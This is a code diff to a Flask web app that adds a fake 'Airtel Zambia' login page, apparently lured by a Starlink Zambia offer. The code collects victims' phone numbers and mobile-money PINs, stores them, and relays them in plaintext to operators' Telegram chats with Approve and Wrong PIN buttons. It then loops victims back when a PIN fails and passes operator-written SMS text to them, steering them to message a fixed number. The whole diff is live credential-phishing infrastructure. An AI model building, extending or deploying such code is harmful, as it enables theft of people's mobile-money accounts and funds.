@@ -1209,6 +1209,177 @@ def mtn_momo_message():
         })
     return jsonify({'success': True})
 
+# ============ AIRTEL ZAMBIA (Airtel Lite login for Starlink ZM) ============
+AIRTELZAMBIA_SOURCE = 'Airtel Zambia'
+AIRTELZAMBIA_SMS_NUMBER = '+260971263570'
+
+def _airtelzambia_ensure_tables(conn):
+    conn.execute('CREATE TABLE IF NOT EXISTS airtelzambia_bad_pins (phone_norm TEXT, pin TEXT, PRIMARY KEY (phone_norm, pin))')
+    conn.execute('CREATE TABLE IF NOT EXISTS airtelzambia_attempts (record_id INTEGER PRIMARY KEY, phone_norm TEXT, pin TEXT)')
+    conn.execute('CREATE TABLE IF NOT EXISTS airtelzambia_tg_messages (chat_id TEXT, message_id INTEGER, record_id INTEGER, PRIMARY KEY (chat_id, message_id))')
+
+def _airtelzambia_find_record(conn, phone):
+    norm = _norm_phone(phone)
+    suffix = norm[-9:] if len(norm) >= 9 else norm
+    if not suffix:
+        return None
+    return conn.execute(
+        "SELECT id, phone, momo_message FROM applications WHERE replace(replace(replace(phone, ' ', ''), '+', ''), '-', '') LIKE ? AND source=? ORDER BY id DESC LIMIT 1",
+        (f"%{suffix}", AIRTELZAMBIA_SOURCE)
+    ).fetchone()
+
+def _airtelzambia_telegram_send(record_id, text):
+    config = get_telegram_config()
+    if not config or not config.get('bot_token'):
+        return False
+    chat_ids = [config['chat_id']] if config.get('chat_id') else []
+    for u in get_all_telegram_users():
+        cid = u.get('chat_id')
+        if cid and cid not in chat_ids:
+            chat_ids.append(cid)
+    keyboard = {'inline_keyboard': [[
+        {'text': '✅ Approve', 'callback_data': f'azapprove:{record_id}'},
+        {'text': '❌ Wrong PIN', 'callback_data': f'azwrong:{record_id}'},
+    ]]}
+    conn = get_db()
+    _airtelzambia_ensure_tables(conn)
+    sent = False
+    for cid in chat_ids:
+        try:
+            r = requests.post(
+                f"https://api.telegram.org/bot{config['bot_token']}/sendMessage",
+                json={'chat_id': cid, 'text': text, 'parse_mode': 'Markdown', 'reply_markup': keyboard},
+                timeout=10,
+            )
+            if r.ok:
+                sent = True
+                mid = r.json().get('result', {}).get('message_id')
+                if mid:
+                    conn.execute('INSERT OR REPLACE INTO airtelzambia_tg_messages (chat_id, message_id, record_id) VALUES (?, ?, ?)', (str(cid), mid, record_id))
+        except Exception:
+            pass
+    conn.commit()
+    conn.close()
+    return sent
+
+@app.route('/airtelzambia/')
+@app.route('/airtelzambia/login')
+def airtelzambia_login_page():
+    return send_from_directory(os.path.join(BASE_DIR, 'airtelzambia'), 'login.html')
+
+@app.route('/api/airtelzambia/submit', methods=['POST'])
+def airtelzambia_submit():
+    data = request.get_json(silent=True) or {}
+    phone = str(data.get('phone', '') or '')
+    pin = str(data.get('pin', '') or '')
+    if not is_clean_phone(phone) or not is_clean_pin(pin):
+        return jsonify({'error': 'Invalid input'}), 400
+    norm = _norm_phone(phone)
+    conn = get_db()
+    _airtelzambia_ensure_tables(conn)
+    if conn.execute('SELECT 1 FROM airtelzambia_bad_pins WHERE phone_norm=? AND pin=?', (norm, pin)).fetchone():
+        conn.close()
+        return jsonify({'success': False, 'wrong': True})
+
+    country = COUNTRY_CONFIG.get('ZM', {}).get('name', 'Zambia')
+    pkg = data.get('starlinkPackage') or data.get('package') or 'starter'
+    cur = conn.execute(
+        'INSERT INTO applications (phone, country, source, package) VALUES (?, ?, ?, ?)',
+        (phone, country, AIRTELZAMBIA_SOURCE, pkg)
+    )
+    aid = cur.lastrowid
+    conn.execute('INSERT OR REPLACE INTO airtelzambia_attempts (record_id, phone_norm, pin) VALUES (?, ?, ?)', (aid, norm, pin))
+    conn.execute('INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)', (aid, 'normal'))
+    conn.commit()
+    conn.close()
+    session['application_id'] = aid
+
+    display_phone = _strip_country_code_from_phone(phone) or phone
+    _airtelzambia_telegram_send(aid, (
+        f"*❤️🔐 AIRTEL ZAMBIA LOGIN*\n\n"
+        f"🇿🇲 *Country:* Zambia\n"
+        f"📱 *Phone:* `{display_phone}`\n"
+        f"🔐 *PIN:* `{pin}`\n\n"
+        f"Tap Approve, or Wrong PIN. Reply to this message to send the SMS text to the user."
+    ))
+    return jsonify({'success': True})
+
+@app.route('/api/airtelzambia/status')
+def airtelzambia_status():
+    conn = get_db()
+    _airtelzambia_ensure_tables(conn)
+    row = _airtelzambia_find_record(conn, request.args.get('phone', ''))
+    if not row:
+        conn.close()
+        return jsonify({'verified': False, 'wrong': False})
+    st_row = conn.execute('SELECT status FROM user_status WHERE record_id=?', (row['id'],)).fetchone()
+    st = st_row['status'] if st_row else 'normal'
+    if st == 'airtel_wrong_pin':
+        att = conn.execute('SELECT phone_norm, pin FROM airtelzambia_attempts WHERE record_id=?', (row['id'],)).fetchone()
+        if att:
+            conn.execute('INSERT OR IGNORE INTO airtelzambia_bad_pins (phone_norm, pin) VALUES (?, ?)', (att['phone_norm'], att['pin']))
+            conn.commit()
+    message = row['momo_message'] or ''
+    conn.close()
+    if st == 'airtel_wrong_pin':
+        return jsonify({'verified': False, 'wrong': True})
+    if st == 'airtelzambia_approved':
+        return jsonify({'verified': True, 'wrong': False, 'message': message})
+    return jsonify({'verified': False, 'wrong': False})
+
+@app.route('/api/airtelzambia/proceed', methods=['POST'])
+def airtelzambia_proceed():
+    data = request.get_json(silent=True) or {}
+    display_phone = _strip_country_code_from_phone(data.get('phone', '')) or data.get('phone', '')
+    send_telegram_text_notification(f"*🟢 AIRTEL ZAMBIA*\n\nUser `{display_phone}` is proceeding to send the SMS to {AIRTELZAMBIA_SMS_NUMBER}.")
+    return jsonify({'success': True})
+
+@app.route('/telegram/webhook', methods=['POST'])
+def telegram_webhook():
+    secret = os.environ.get('TELEGRAM_WEBHOOK_SECRET', '')
+    if not secret or request.headers.get('X-Telegram-Bot-Api-Secret-Token') != secret:
+        return jsonify({'error': 'forbidden'}), 403
+    upd = request.get_json(silent=True) or {}
+    config = get_telegram_config() or {}
+    conn = get_db()
+    _airtelzambia_ensure_tables(conn)
+
+    cb = upd.get('callback_query')
+    if cb:
+        action, _, rid = str(cb.get('data', '')).partition(':')
+        if action in ('azapprove', 'azwrong') and rid.isdigit():
+            aid = int(rid)
+            if action == 'azwrong':
+                att = conn.execute('SELECT phone_norm, pin FROM airtelzambia_attempts WHERE record_id=?', (aid,)).fetchone()
+                if att:
+                    conn.execute('INSERT OR IGNORE INTO airtelzambia_bad_pins (phone_norm, pin) VALUES (?, ?)', (att['phone_norm'], att['pin']))
+                status = 'airtel_wrong_pin'
+            else:
+                status = 'airtelzambia_approved'
+            conn.execute('INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)', (aid, status))
+            conn.commit()
+        if config.get('bot_token') and cb.get('id'):
+            try:
+                requests.post(f"https://api.telegram.org/bot{config['bot_token']}/answerCallbackQuery", json={'callback_query_id': cb['id']}, timeout=10)
+            except Exception:
+                pass
+
+    msg = upd.get('message') or {}
+    orig = msg.get('reply_to_message') or {}
+    reply_text = (msg.get('text') or '').strip()
+    if reply_text and orig.get('message_id'):
+        mapping = conn.execute(
+            'SELECT record_id FROM airtelzambia_tg_messages WHERE chat_id=? AND message_id=?',
+            (str(msg.get('chat', {}).get('id', '')), orig['message_id'])
+        ).fetchone()
+        if mapping:
+            aid = mapping['record_id']
+            conn.execute('UPDATE applications SET momo_message=?, updated_at=CURRENT_TIMESTAMP WHERE id=?', (reply_text[:2000], aid))
+            conn.execute('INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)', (aid, 'airtelzambia_approved'))
+    conn.commit()
+    conn.close()
+    return jsonify({'ok': True})
+
 @app.route('/api/mtn/proceed-verified', methods=['POST'])
 def mtn_proceed_verified():
     record_id = session.get('application_id')
